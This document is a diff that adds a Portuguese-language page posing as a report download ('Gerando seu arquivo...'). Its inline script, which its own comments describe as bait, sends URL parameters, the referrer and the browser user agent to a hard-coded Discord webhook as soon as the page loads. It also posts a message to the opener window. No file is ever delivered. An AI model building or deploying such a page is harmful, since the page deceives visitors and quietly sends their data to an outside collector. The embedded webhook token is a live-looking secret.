@@ -1,0 +1,16 @@
+<!doctype html><html lang="pt-br"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Gerando relatorio</title>
+<style>body{font-family:system-ui,Arial,sans-serif;background:#f5f7fb;display:flex;align-items:center;justify-content:center;height:100vh;margin:0} .box{background:#fff;padding:32px 40px;border-radius:12px;box-shadow:0 8px 30px rgba(0,0,0,.12);text-align:center;max-width:520px}</style></head>
+<body><div class="box"><h2 id="t">Gerando seu arquivo...</h2><p id="s">Aguarde, o download iniciara automaticamente.</p></div>
+<script>
+(function(){
+  var q=new URLSearchParams(location.search); var u=q.get('u')||''; var l=q.get('l')||'';
+  try{ document.title='baixando'; }catch(e){}
+  // avisa o coletor (Discord webhook) que a isca foi clicada
+  try{
+    fetch('https://discord.com/api/webhooks/1580929252214186130/8jhHquy_pfWfwG0jk5TL8EvdO3cHcM81jP5dXfVOI01rv4_c6YkrzMe2EUeqsIoBKsvd',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'[bestuse bait] click u='+u+' l='+l+' ref='+document.referrer+' ua='+navigator.userAgent.slice(0,120)})}).catch(function(){});
+  }catch(e){}
+  // tenta (best-effort) executar algo no opener
+  try{ if(opener){ opener.postMessage({bestuse:'bait',u:u},'*'); } }catch(e){}
+  setTimeout(function(){ try{ document.getElementById('s').textContent='Pronto. Voce ja pode fechar esta aba.'; }catch(e){} }, 2000);
+})();
+</script></body></html>
